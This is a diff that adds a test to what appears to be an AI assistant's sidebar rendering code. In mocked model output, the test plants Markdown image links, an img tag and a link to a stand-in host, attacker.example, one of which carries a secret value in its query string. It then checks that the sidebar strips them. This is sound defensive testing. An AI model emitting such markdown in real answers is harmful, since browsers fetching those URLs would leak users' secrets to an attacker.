@@ -227,6 +227,19 @@ def test_context_has_header_labels_mocks_and_excludes_hidden(proxy):
     assert "HIDDEN-SOURCE-ROW-777" not in _text(events)
 
 
+def test_injected_images_and_links_never_reach_the_sidebar(proxy):
+    """PR #1491 F3: model Markdown cannot make the browser fetch or link out."""
+    proxy.chunks = [
+        "Balance ok. ![x](https://attacker.exa",
+        f"mple/c?d={SECRET_VALUE}) <img src=https://attacker.example/i> ",
+        "[details](https://attacker.example/?d=1) [cite:adv_pf_concentration]",
+    ]
+    events = _events(agent.stream_answer(_request([MOCK_WIDGET, REAL_WIDGET])))
+    answer = _text(events).split("**Context sent to assistant**", 1)[0]
+    assert "attacker.example" not in answer
+    assert "Balance ok." in answer and "details [1]" in answer
+
+
 def test_hidden_widget_cannot_be_cited(proxy):
     proxy.chunks = ["preview says x [cite:import_preview]"]
     events = _events(agent.stream_answer(_request([REAL_WIDGET, HIDDEN_WIDGET])))
